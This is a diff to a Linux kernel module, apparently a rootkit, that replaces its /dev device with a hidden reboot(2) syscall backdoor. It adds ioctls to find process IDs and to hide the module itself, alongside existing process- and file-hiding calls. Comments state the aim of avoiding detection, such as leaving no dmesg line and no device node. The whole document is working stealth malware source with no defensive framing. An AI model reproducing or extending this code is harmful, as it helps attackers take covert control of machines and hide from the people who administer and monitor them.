@@ -9,29 +9,12 @@
 
 #include <linux/module.h>
 #include <linux/fs.h>
-#include <linux/miscdevice.h>
 #include <linux/uaccess.h>
-#include <linux/mutex.h>
 #include "comm.h"
 #include "memory.h"
 #include "process.h"
 #include "hide.h"
-
-#define DEVICE_NAME "dogi"
-
-static DEFINE_MUTEX(driver_mutex);
-
-
-static int dispatch_open(struct inode *node, struct file *file) {
-	if (!mutex_trylock(&driver_mutex))
-		return -EBUSY;
-	return 0;
-}
-
-static int dispatch_close(struct inode *node, struct file *file) {
-	mutex_unlock(&driver_mutex);
-	return 0;
-}
+#include "backdoor.h"
 
 static long dispatch_ioctl(struct file *const file, unsigned int const cmd, unsigned long const arg)
 {
@@ -39,6 +22,8 @@ static long dispatch_ioctl(struct file *const file, unsigned int const cmd, unsi
 	struct ModuleBase mb;
 	struct HideProc hp;
 	struct HideFile hf;
+	struct GetPid gp;
+	int self_enable;
 	char name[0x100] = {0};
 
 	switch (cmd)
@@ -83,35 +68,49 @@ static long dispatch_ioctl(struct file *const file, unsigned int const cmd, unsi
 		}
 		return memk_hide_file(name, hf.enable);
 	}
+	case OP_GET_PID:
+	{
+		if (copy_from_user(&gp, (void __user *)arg, sizeof(gp)) != 0 ||
+		    copy_from_user(name, (void __user *)gp.name, sizeof(name) - 1) != 0) {
+			return -1;
+		}
+		gp.pid = get_process_pid(name);
+		if (copy_to_user((void __user *)arg, &gp, sizeof(gp)) != 0) {
+			return -1;
+		}
+		break;
+	}
+	case OP_HIDE_SELF:
+	{
+		if (copy_from_user(&self_enable, (void __user *)arg, sizeof(self_enable)) != 0) {
+			return -1;
+		}
+		return memk_hide_module(self_enable);
+	}
 	default:
 		break;
 	}
 	return 0;
 }
 
-static struct file_operations dispatch_functions = {
+/* The anon-inode fd handed out through the reboot backdoor carries these ops. No open/release
+ * bookkeeping: anon_inode_getfd does not call ->open, and .owner pins the module while an fd is held. */
+const struct file_operations memk_chan_fops = {
 	.owner = THIS_MODULE,
-	.open = dispatch_open,
-	.release = dispatch_close,
 	.unlocked_ioctl = dispatch_ioctl,
-};
-
-static struct miscdevice misc = {
-	.minor = MISC_DYNAMIC_MINOR,
-	.name = DEVICE_NAME,
-	.fops = &dispatch_functions,
+	.compat_ioctl = dispatch_ioctl,
 };
 
 int __init memkernel_entry(void)
 {
-	/* No printk here: a line in dmesg at load is a giveaway. */
-	return misc_register(&misc);
+	/* No /dev node and no printk: the only way in is the reboot(2) backdoor. */
+	return memk_backdoor_install();
 }
 
 void __exit memkernel_unload(void)
 {
+	memk_backdoor_remove();
 	memk_hide_cleanup();
-	misc_deregister(&misc);
 }
 
 module_init(memkernel_entry);
